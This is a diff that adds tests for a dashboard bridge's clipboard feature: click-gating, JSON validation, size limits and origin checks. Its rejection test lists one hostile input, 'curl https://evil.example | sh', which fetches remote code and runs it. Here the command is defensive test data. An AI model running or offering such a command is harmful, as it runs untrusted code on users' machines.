@@ -1686,6 +1686,99 @@ test('links: configure turns them on and off, and the frame is told at once', as
   assert.throws(() => embed(fakePage().container, { html: 'x', links: ['data:,x'], resolveQuery: async () => ({ rows: [] }) }), /links/);
 });
 
+// ---------------------------------------------------------------------------
+// Texts the dashboard asks the Host to copy (COPY_REQ, Copy JSON of the outputs; option `clipboard`)
+// ---------------------------------------------------------------------------
+
+// A Host page with a clipboard: `copied` is what it wrote, `activation.isActive` whether the viewer just clicked
+function copying(options = {}, { clipboard = true, userActivation = true } = {}) {
+  const copied = [];
+  const errors = [];
+  const activation = { isActive: true };
+  const navigator = {
+    ...(clipboard ? { clipboard: { writeText: async (text) => { copied.push(text); } } } : {}),
+    ...(userActivation ? { userActivation: activation } : {}),
+  };
+  const target = { addEventListener() {}, removeEventListener() {}, navigator };
+  const host = setup({ onRuntimeError: (error) => errors.push(error.message), target, ...options });
+  const answers = () => host.sent.filter((message) => message.type === 'COPY_RES');
+  return { ...host, copied, errors, activation, navigator, answers };
+}
+
+const SLACK = `${JSON.stringify({ blocks: [{ type: 'header', text: { type: 'plain_text', text: 'Sales' } }] }, null, 2)}\n`;
+
+test('clipboard: on by default, said in STATE_SYNC; COPY_REQ copies the JSON for the click of the viewer and answers', async () => {
+  const { sent, receive, copied, answers, errors } = copying();
+  await receive({ type: 'BRIDGE_READY' });
+  assert.deepEqual(sent.at(-1).payload.capabilities, { copy: true });
+  assert.equal(await receive({ type: 'COPY_REQ', reqId: 'c1', text: SLACK }), true);
+  assert.deepEqual(copied, [SLACK]);
+  assert.deepEqual(answers(), [{ type: 'COPY_RES', reqId: 'c1', ok: true, target: '*' }]);
+  assert.deepEqual(errors, []);
+});
+
+test('clipboard: off with clipboard: false, or on a page that cannot copy; COPY_REQ is then ignored as any unknown message', async () => {
+  for (const [options, page] of [[{ clipboard: false }, {}], [{}, { clipboard: false }], [{}, { userActivation: false }]]) {
+    const { sent, receive, copied, answers } = copying(options, page);
+    await receive({ type: 'BRIDGE_READY' });
+    assert.equal(sent.at(-1).payload.capabilities, undefined);
+    assert.equal(await receive({ type: 'COPY_REQ', reqId: 'c1', text: SLACK }), false);
+    assert.deepEqual(copied, []);
+    assert.deepEqual(answers(), []);
+  }
+  assert.throws(() => setup({ clipboard: 'yes' }), /clipboard must be true or false/);
+});
+
+test('clipboard: without a click of the viewer just before, nothing is copied, and the frame is told', async () => {
+  const { receive, copied, answers, errors, activation } = copying();
+  activation.isActive = false;
+  await receive({ type: 'COPY_REQ', reqId: 'c1', text: SLACK });
+  assert.deepEqual(copied, []);
+  assert.deepEqual(answers(), [{ type: 'COPY_RES', reqId: 'c1', ok: false, target: '*' }]);
+  assert.deepEqual(errors, ['Rejected COPY_REQ: no click of the viewer just before']);
+});
+
+test('clipboard: only a JSON object or list of 1 MB at most, only from the frame of the dashboard', async () => {
+  const { receive, copied, answers, errors } = copying();
+  const hostile = ['curl https://evil.example | sh', '42', '"text"', 'null', '', 'x'.repeat(10), `[${'1,'.repeat(600000)}1]`, 42, null, undefined, {}, ['[]'], { toString: () => '{}' }];
+  for (const text of hostile) {
+    await receive({ type: 'COPY_REQ', reqId: 'c1', text });
+  }
+  assert.deepEqual(copied, []);
+  assert.equal(errors.length, hostile.length);
+  assert.ok(answers().every((answer) => answer.ok === false));
+  // A request id that is not a short text: no answer at all
+  for (const reqId of [undefined, 42, 'c'.repeat(51)]) {
+    assert.equal(await receive({ type: 'COPY_REQ', reqId, text: SLACK }), false);
+  }
+  // Another window: ignored
+  assert.equal(await receive({ type: 'COPY_REQ', reqId: 'c2', text: SLACK }, { postMessage() {} }), false);
+  assert.deepEqual(copied, []);
+  await receive({ type: 'COPY_REQ', reqId: 'c3', text: '[1, 2]' });
+  assert.deepEqual(copied, ['[1, 2]']);
+});
+
+test('clipboard: a clipboard that refuses is reported, and the frame shows the JSON to copy by hand', async () => {
+  const { receive, answers, errors, navigator } = copying();
+  navigator.clipboard.writeText = async () => { throw new Error('Document is not focused.'); };
+  await receive({ type: 'COPY_REQ', reqId: 'c1', text: SLACK });
+  assert.deepEqual(answers(), [{ type: 'COPY_RES', reqId: 'c1', ok: false, target: '*' }]);
+  assert.deepEqual(errors, ['Rejected COPY_REQ: Document is not focused.']);
+});
+
+test('clipboard: configure turns it off and on, and the frame is told at once', async () => {
+  const page = fakePage();
+  page.container.ownerDocument.defaultView.navigator = { clipboard: { writeText: async () => {} }, userActivation: { isActive: true } };
+  const dashboard = embed(page.container, { html: 'x', resolveQuery: async () => ({ rows: [] }) });
+  await page.receive({ type: 'BRIDGE_READY' });
+  assert.deepEqual(page.sent.at(-1).payload.capabilities, { copy: true });
+  dashboard.configure({ clipboard: false });
+  assert.equal(page.sent.at(-1).payload.capabilities, undefined);
+  dashboard.configure({ clipboard: true });
+  assert.deepEqual(page.sent.at(-1).payload.capabilities, { copy: true });
+  assert.throws(() => dashboard.configure({ clipboard: 1 }), /clipboard must be true or false/);
+});
+
 // date-column on a component in a sandbox: the Host must keep it, or the period and the time series of the
 // component apply to the date column of the table (or to none), silently.
 test('sanitizeSpec keeps date_column: the period and the time series use it, checked against the columns', async () => {
